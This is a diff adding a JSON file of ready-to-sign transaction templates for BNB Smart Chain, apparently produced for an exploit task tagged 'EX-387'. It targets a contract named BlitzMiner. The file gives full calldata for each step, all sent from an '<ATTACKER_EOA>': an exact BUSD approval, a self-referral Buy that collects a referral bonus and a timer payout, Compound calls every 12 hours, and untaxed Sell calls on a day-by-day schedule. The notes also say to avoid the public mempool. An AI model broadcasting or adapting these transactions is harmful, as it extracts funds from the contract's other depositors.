@@ -1,0 +1,40 @@
+{
+ "chain_id": 56,
+ "network": "BNB Smart Chain",
+ "pinned_block": 142306078,
+ "note": "EX-387 GO maturity_gated templates. Replace placeholder ref/from with your EOA address; approve exact 5 BUSD then Buy(self-ref), Compound(true) every 12h per schedule and Sell() >=24h after last compound when dailyCompoundBonus>=2. Use run.sh --broadcast for guarded per-op execution. Do not broadcast from public mempool if possible.",
+ "transactions": [
+  {
+   "step": "approve_exact_5_BUSD",
+   "from": "<ATTACKER_EOA>",
+   "to": "0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56",
+   "value_hex": "0x0",
+   "data": "0x095ea7b3000000000000000000000000a03a23450662bdb4a37fce0d5910a17eb9512e120000000000000000000000000000000000000000000000004563918244f40000",
+   "note": "BUSD.approve(BlitzMiner,5e18) - exact allowance only"
+  },
+  {
+   "step": "buy_5_BUSD_self_referral",
+   "from": "<ATTACKER_EOA>",
+   "to": "0xa03a23450662Bdb4A37fCe0d5910a17EB9512e12",
+   "value_hex": "0x0",
+   "data": "0xe3d4187f000000000000000000000000000000000000000000000000000000000000dead0000000000000000000000000000000000000000000000004563918244f40000",
+   "note": "Buy(ref,5e18) from attacker; template uses 0x...dEaD placeholder -> replace ref with YOUR EOA address (self-referral 8%=0.4 BUSD); triggers Timer 17.334 BUSD payout; bonus becomes 1"
+  },
+  {
+   "step": "compound_true_12h",
+   "from": "<ATTACKER_EOA>",
+   "to": "0xa03a23450662Bdb4A37fCe0d5910a17EB9512e12",
+   "value_hex": "0x0",
+   "data": "0xe05e6cc90000000000000000000000000000000000000000000000000000000000000001",
+   "note": "Compound(true); call at +12h intervals: 12 initial compounds days0.5-6, then 2 per 48h cycle (at +12h,+24h after each Sell); bonus increments if >=12h; miners grow"
+  },
+  {
+   "step": "sell_untaxed_24h_after_compound",
+   "from": "<ATTACKER_EOA>",
+   "to": "0xa03a23450662Bdb4A37fCe0d5910a17EB9512e12",
+   "value_hex": "0x0",
+   "data": "0xaea90cb8",
+   "note": "Sell(); requires dailyCompoundBonus>=2 and >=24h since last compound for full accrual+no 60% tax; first sell day7; then day9,11,...,25 (earliest net>=5),27 recommended; continue every 48h until marginal payout < gas (~day145 max)"
+  }
+ ]
+}
